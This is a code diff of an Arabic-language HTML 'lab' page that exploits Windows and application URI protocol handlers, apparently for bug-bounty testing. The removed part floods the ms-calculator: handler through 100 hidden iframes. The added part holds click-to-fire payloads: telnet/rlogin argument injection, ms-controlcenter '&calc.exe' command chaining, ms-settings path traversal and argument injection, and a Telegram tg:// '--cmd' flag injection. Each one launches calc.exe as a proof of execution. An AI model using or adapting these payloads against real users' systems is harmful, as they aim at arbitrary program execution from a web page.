@@ -2,66 +2,52 @@
 <html lang="ar" dir="rtl">
 <head>
     <meta charset="UTF-8">
-    <title>Protocol Flooder Lab</title>
+    <title>Bounty Hunter Protocol Lab</title>
     <style>
-        body { background: #1a0000; color: #ff0000; font-family: 'Courier New', monospace; text-align: center; padding-top: 100px; }
-        .warning { border: 2px solid red; padding: 20px; display: inline-block; background: #000; }
-        .flood-btn { 
-            background: red; 
-            color: white; 
-            padding: 20px 40px; 
-            font-size: 24px; 
-            border: none; 
-            cursor: pointer; 
-            font-weight: bold;
-            box-shadow: 0 0 20px red;
-        }
-        .flood-btn:hover { background: darkred; }
-        #counter { font-size: 20px; color: yellow; margin-top: 20px; }
+        body { background: #0a0a0a; color: #00ff41; font-family: monospace; padding: 20px; }
+        .target-card { border: 1px dashed #00ff41; padding: 15px; margin: 10px; background: #111; }
+        .payload-btn { background: #ff0000; color: white; border: none; padding: 10px; cursor: pointer; margin: 5px; font-weight: bold; }
+        .payload-btn:hover { background: #00ff41; color: black; }
+        h2 { color: #ff00ff; border-bottom: 1px solid #ff00ff; }
     </style>
 </head>
 <body>
 
-    <div class="warning">
-        <h1>تحذير: وحدة إغراق البروتوكولات (Flood Mode)</h1>
-        <p>هذا الكود سيحاول فتح البروتوكول 100 مرة ورا بعض بسرعة جداً.</p>
-        
-        <button class="flood-btn" id="startFlood">ابدأ هجوم الـ FLOOD</button>
-        <div id="counter">المحاولات: 0</div>
+    <h1>Protocol Exploitation Lab (System Targets)</h1>
+
+    <div class="target-card">
+        <h2>1. Telnet/Rlogin (Rundll32 Injection)</h2>
+        <p>الأمر المستهدف: url.dll,TelnetProtocolHandler %l</p>
+        <button class="payload-btn" onclick="run('telnet://127.0.0.1%20-f%20calc.exe')">حقن ملف Log (Calc)</button>
+        <button class="payload-btn" onclick="run('rlogin://-f%20notepad.exe')">حقن Rlogin</button>
     </div>
 
-<script>
-    document.getElementById('startFlood').addEventListener('click', function() {
-        let count = 0;
-        const maxRequests = 100; // عدد المرات اللي هيفتح فيها
-        const counterDiv = document.getElementById('counter');
+    <div class="target-card">
+        <h2>2. ShellHost.exe (ms-controlcenter)</h2>
+        <p>الأمر المستهدف: ShellHost.exe url=%1</p>
+        <button class="payload-btn" onclick="run('ms-controlcenter://&calc.exe')">حقن & Calc</button>
+        <button class="payload-btn" onclick="run('ms-controlcenter://\u0022&calc.exe\u0022')">حقن Quotes</button>
+    </div>
 
-        // استخدام setInterval لعمل "رشاش" أوامر
-        const floodInterval = setInterval(() => {
-            if (count >= maxRequests) {
-                clearInterval(floodInterval);
-                counterDiv.innerText = "انتهى الهجوم: تم إرسال 100 طلب.";
-                return;
-            }
+    <div class="target-card">
+        <h2>3. LaunchWinApp (Settings)</h2>
+        <p>الأهداف: ms-settings-connectabledevices / ms-availablenetworks</p>
+        <button class="payload-btn" onclick="run('ms-availablenetworks:../../../../Windows/System32/calc.exe')">Path Traversal</button>
+        <button class="payload-btn" onclick="run('ms-settings-displays-topology:test\u0022 --args calc.exe')">Argument Injection</button>
+    </div>
 
-            count++;
-            counterDiv.innerText = "المحاولات: " + count;
+    <div class="target-card">
+        <h2>4. Telegram Desktop (tg)</h2>
+        <p>الأمر المستهدف: Telegram.exe -- %1</p>
+        <button class="payload-btn" onclick="run('tg://test/--cmd=calc.exe')">حقن Command Flag</button>
+    </div>
 
-            // بنستخدم iframe مخفي لكل طلب عشان نغرق المتصفح بالطلبات في الخلفية
-            let ifr = document.createElement('iframe');
-            // تقدر تغير ms-calculator لأي بروتوكول تاني زي ms-msdt أو WdMam
-            ifr.src = 'ms-calculator:test?payload=' + count; 
-            ifr.style.display = 'none';
-            document.body.appendChild(ifr);
-
-            // بنشيل الـ iframe بعد ثانية عشان ميتقلش المتصفح
-            setTimeout(() => {
-                document.body.removeChild(ifr);
-            }, 1000);
-
-        }, 50); // يبعت طلب كل 50 مللي ثانية (سرعة رهيبة)
-    });
-</script>
-
+    <script>
+        function run(url) {
+            console.log("Testing Payload: " + url);
+            // فتح في نافذة صغيرة عشان رسالة الـ Open تظهر وتثبت
+            window.open(url, '_blank', 'width=100,height=100');
+        }
+    </script>
 </body>
 </html>
